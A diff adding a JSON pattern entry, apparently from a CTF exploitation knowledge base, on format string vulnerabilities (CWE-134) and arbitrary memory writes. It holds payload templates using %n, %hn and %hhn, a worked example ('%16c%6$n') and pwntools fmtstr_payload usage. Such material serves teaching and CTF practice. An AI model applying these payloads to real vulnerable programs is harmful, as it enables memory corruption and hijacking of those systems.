@@ -1,0 +1,56 @@
+{
+  "pattern_id": "FMT-007",
+  "pattern_name": "格式化字符串漏洞 - 任意地址写",
+  "category": "Format String Vulnerability",
+  "cwe": "CWE-134",
+  "description": "利用格式化字符串的%n功能实现任意地址写入",
+  "detection_patterns": [
+    "printf(user_input)",
+    "Partial RELRO或No RELRO",
+    "可多次触发漏洞"
+  ],
+  "exploit_patterns": [
+    {
+      "type": "byte_write",
+      "payload_pattern": "%{value}c%{offset}$hhn",
+      "purpose": "写入单字节",
+      "range": "0-255"
+    },
+    {
+      "type": "word_write",
+      "payload_pattern": "%{value}c%{offset}$hn",
+      "purpose": "写入双字节",
+      "range": "0-65535"
+    },
+    {
+      "type": "dword_write",
+      "payload_pattern": "%{value}c%{offset}$n",
+      "purpose": "写入四字节",
+      "range": "0-4294967295"
+    },
+    {
+      "type": "multi_write",
+      "payload_pattern": "fmtstr_payload(offset, {addr1: value1, addr2: value2})",
+      "purpose": "使用pwntools自动构造多地址写入payload"
+    }
+  ],
+  "write_strategy": {
+    "small_value": {
+      "method": "直接使用%n写入",
+      "example": "写入0x10: %16c%6$n"
+    },
+    "large_value": {
+      "method": "分字节写入",
+      "example": "写入0x12345678: 分别写入0x78, 0x56, 0x34, 0x12到addr, addr+1, addr+2, addr+3"
+    }
+  },
+  "fmtstr_payload_usage": {
+    "basic": "fmtstr_payload(offset, {addr: value})",
+    "with_padding": "fmtstr_payload(offset, {addr: value}, written)",
+    "write_size": "fmtstr_payload(offset, {addr: value}, written, write_size='byte/short/int')"
+  },
+  "references": [
+    "https://ctf-wiki.org/pwn/linux/user-mode/fmtstr/",
+    "https://pwntools.readthedocs.io/en/stable/fmtstr.html"
+  ]
+}
